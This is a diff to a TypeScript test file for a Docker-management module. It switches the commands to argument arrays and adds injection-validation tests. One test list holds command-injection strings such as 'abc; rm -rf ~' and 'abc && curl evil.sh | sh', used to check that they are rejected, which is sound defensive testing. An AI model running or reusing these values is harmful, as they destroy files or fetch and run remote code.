@@ -12,19 +12,22 @@ import {
   removeContainer,
   fetchLogs,
   fetchStats,
+  InvalidDockerArgumentError,
 } from '../../composables/useDockerApi'
 
-vi.mock('@/composables/useNeutralinoCmd', () => ({
-  runCmd: vi.fn<typeof import('@/composables/useNeutralinoCmd')['runCmd']>(),
+vi.mock('@/composables/useNativeCmd', () => ({
+  runCmd: vi.fn<typeof import('@/composables/useNativeCmd')['runCmd']>(),
+  runProgram: vi.fn<typeof import('@/composables/useNativeCmd')['runProgram']>(),
 }))
 
-import { runCmd } from '../../../../composables/useNeutralinoCmd'
+import { runCmd, runProgram } from '../../../../composables/useNativeCmd'
 const mockRunCmd = vi.mocked(runCmd)
+const mockRunProgram = vi.mocked(runProgram)
 
 beforeEach(() => {
   mockRunCmd.mockReset()
-  // @ts-expect-error — solo nei test: window.NL_OS non esiste in jsdom
-  delete window.NL_OS
+  mockRunProgram.mockReset()
+  vi.unstubAllEnvs()
 })
 
 describe('pingDocker', () => {
@@ -58,8 +61,7 @@ describe('pingDocker', () => {
   })
 
   it('su Windows salta il controllo systemctl e chiama solo docker info', async () => {
-    // @ts-expect-error solo nei test
-    window.NL_OS = 'Windows'
+    vi.stubEnv('TAURI_ENV_PLATFORM', 'windows')
     mockRunCmd.mockResolvedValue({ stdout: 'ok', stderr: '', exitCode: 0 })
 
     expect(await pingDocker()).toBe(true)
@@ -134,21 +136,21 @@ describe('fetchImages', () => {
 
 describe('removeImage', () => {
   it('usa -f (force) di default', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
     await removeImage('img1')
-    expect(mockRunCmd).toHaveBeenCalledWith('docker rmi -f img1')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['rmi', '-f', 'img1'])
   })
 
   it('omette -f quando force=false', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
     await removeImage('img1', false)
-    expect(mockRunCmd).toHaveBeenCalledWith('docker rmi  img1')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['rmi', 'img1'])
   })
 })
 
 describe('pullImage', () => {
   it('segnala connessione, poi ogni riga di output, poi il completamento', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: 'Pulling fs layer\nDownload complete', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: 'Pulling fs layer\nDownload complete', stderr: '', exitCode: 0 })
     const onProgress = vi.fn<(progress: PullProgress) => void>()
 
     await pullImage('nginx:latest', onProgress)
@@ -164,7 +166,7 @@ describe('pullImage', () => {
   })
 
   it('in caso di errore segnala done:true con error e rilancia l\'eccezione', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: 'manifest not found', exitCode: 1 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: 'manifest not found', exitCode: 1 })
     const onProgress = vi.fn<(progress: PullProgress) => void>()
 
     await expect(pullImage('nope:latest', onProgress)).rejects.toThrow('manifest not found')
@@ -219,37 +221,37 @@ describe('fetchContainers', () => {
 
 describe('azioni container: start/stop/restart/remove', () => {
   it('start lancia un errore leggibile se il comando fallisce', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: 'no such container', exitCode: 1 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: 'no such container', exitCode: 1 })
     await expect(startContainer('abc')).rejects.toThrow('no such container')
   })
 
   it('start non lancia nulla se il comando riesce', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: 'abc', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: 'abc', stderr: '', exitCode: 0 })
     await expect(startContainer('abc')).resolves.toBeUndefined()
   })
 
   it('stop/restart/remove usano il comando docker corretto', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
 
     await stopContainer('abc')
-    expect(mockRunCmd).toHaveBeenCalledWith('docker stop abc')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['stop', 'abc'])
 
     await restartContainer('abc')
-    expect(mockRunCmd).toHaveBeenCalledWith('docker restart abc')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['restart', 'abc'])
 
     await removeContainer('abc')
-    expect(mockRunCmd).toHaveBeenCalledWith('docker rm -f abc')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['rm', '-f', 'abc'])
   })
 
   it('un errore generico senza stderr usa un messaggio di fallback', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 1 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 1 })
     await expect(stopContainer('abc')).rejects.toThrow('Failed to stop abc')
   })
 })
 
 describe('fetchLogs', () => {
   it('unisce stdout e stderr e li riordina per timestamp', async () => {
-    mockRunCmd.mockResolvedValue({
+    mockRunProgram.mockResolvedValue({
       stdout: '2024-01-01T10:00:02.000Z first line stdout\n2024-01-01T10:00:00.000Z earlier stdout',
       stderr: '2024-01-01T10:00:01.000Z middle line stderr',
       exitCode: 0,
@@ -263,21 +265,21 @@ describe('fetchLogs', () => {
   })
 
   it('scarta le righe vuote', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '2024-01-01T10:00:00.000Z ok\n\n', stderr: '\n', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: '2024-01-01T10:00:00.000Z ok\n\n', stderr: '\n', exitCode: 0 })
     const lines = await fetchLogs('abc')
     expect(lines).toHaveLength(1)
   })
 
   it('passa il tail personalizzato al comando docker logs', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
     await fetchLogs('abc', 50)
-    expect(mockRunCmd).toHaveBeenCalledWith('docker logs --tail 50 --timestamps abc')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['logs', '--tail', '50', '--timestamps', 'abc'])
   })
 })
 
 describe('fetchStats', () => {
   it('fa il parsing di CPU%, memoria e rete', async () => {
-    mockRunCmd.mockResolvedValue({
+    mockRunProgram.mockResolvedValue({
       stdout: JSON.stringify({
         ID: 'abc', CPUPerc: '12.34%', MemUsage: '128MiB / 2GiB', MemPerc: '6.25%', NetIO: '1.2kB / 500B',
       }),
@@ -296,10 +298,68 @@ describe('fetchStats', () => {
   })
 
   it('torna stats vuote (tutti zero) se il container non è in running', async () => {
-    mockRunCmd.mockResolvedValue({ stdout: '', stderr: '', exitCode: 1 })
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 1 })
 
     const stats = await fetchStats('abc')
 
     expect(stats).toEqual({ id: 'abc', cpuPercent: 0, memUsage: 0, memLimit: 0, memPercent: 0, netRx: 0, netTx: 0 })
+  })
+})
+
+describe('validazione argomenti (niente injection)', () => {
+  const malicious = [
+    'abc; rm -rf ~',
+    'abc && curl evil.sh | sh',
+    '$(id)',
+    '`id`',
+    'abc\nid',
+    'abc id',
+    '--help',
+    '-f',
+    '',
+  ]
+
+  it.each(malicious)('le azioni container rifiutano %j senza eseguire nulla', async (id) => {
+    for (const action of [startContainer, stopContainer, restartContainer, removeContainer, fetchStats]) {
+      await expect(action(id)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    }
+    await expect(fetchLogs(id)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    expect(mockRunProgram).not.toHaveBeenCalled()
+    expect(mockRunCmd).not.toHaveBeenCalled()
+  })
+
+  it.each(malicious)('pull e rmi rifiutano %j senza eseguire nulla', async (name) => {
+    const onProgress = vi.fn<(progress: PullProgress) => void>()
+    await expect(pullImage(name, onProgress)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    expect(onProgress.mock.calls.at(-1)![0]).toMatchObject({ done: true })
+    expect(onProgress.mock.calls.at(-1)![0].error).toBeTruthy()
+    await expect(removeImage(name)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    expect(mockRunProgram).not.toHaveBeenCalled()
+  })
+
+  it.each([
+    'nginx',
+    'nginx:1.27-alpine',
+    'library/nginx:latest',
+    'ghcr.io/owner/app:v1.2.3',
+    'localhost:5000/team/app',
+    'nginx@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef',
+    'sha256:0123456789ab',
+  ])('pull accetta il riferimento valido %s e lo passa come argomento singolo', async (name) => {
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    await pullImage(name, () => {})
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['pull', name])
+  })
+
+  it('accetta nomi container con _ . -', async () => {
+    mockRunProgram.mockResolvedValue({ stdout: '', stderr: '', exitCode: 0 })
+    await startContainer('my_app-1.web')
+    expect(mockRunProgram).toHaveBeenCalledWith('docker', ['start', 'my_app-1.web'])
+  })
+
+  it('fetchLogs rifiuta un tail non intero o non positivo', async () => {
+    await expect(fetchLogs('abc', 0)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    await expect(fetchLogs('abc', 1.5)).rejects.toBeInstanceOf(InvalidDockerArgumentError)
+    expect(mockRunProgram).not.toHaveBeenCalled()
   })
 })
